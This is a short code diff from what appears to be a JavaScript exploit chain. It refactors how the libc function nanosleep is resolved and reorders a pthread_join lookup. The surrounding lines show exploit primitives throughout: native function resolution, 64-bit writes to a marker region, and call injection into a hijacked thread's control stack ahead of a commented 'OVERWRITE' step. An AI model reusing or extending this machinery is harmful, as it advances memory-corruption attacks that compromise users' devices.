@@ -411,8 +411,9 @@
   let STRNCMP = func_resolve("strncmp");
   let STRRCHR = func_resolve("strrchr");
   let PTHREAD_SELF = func_resolve("pthread_self");
-  let PTHREAD_JOIN = func_resolve("pthread_join");
+  let NANOSLEEP = func_resolve("nanosleep");
   let PTHREAD_CREATE = func_resolve("pthread_create");
+  let PTHREAD_JOIN = func_resolve("pthread_join");
   let PTHREAD_DETACH = func_resolve("pthread_detach");
   let WRITE = func_resolve("write");
   let REMOVE = func_resolve("remove");
@@ -904,7 +905,7 @@
     tcall_init_call(control_stack);
     uwrite64(_marker_surface + 0x3F28n, 0x5350330000000000n); // "SP3\0" — init_call done
     // Call 1: nanosleep(500us) — brief delay before OVERWRITE
-    tcall_insert_call(control_stack, data_stack, false, func_resolve("nanosleep"),
+    tcall_insert_call(control_stack, data_stack, false, NANOSLEEP,
       rqtp, 0n, 0n, 0n, 0n, 0n, 0n, 0n
     );
     uwrite64(_marker_surface + 0x3F28n, 0x5350340000000000n); // "SP4\0" — nanosleep inserted
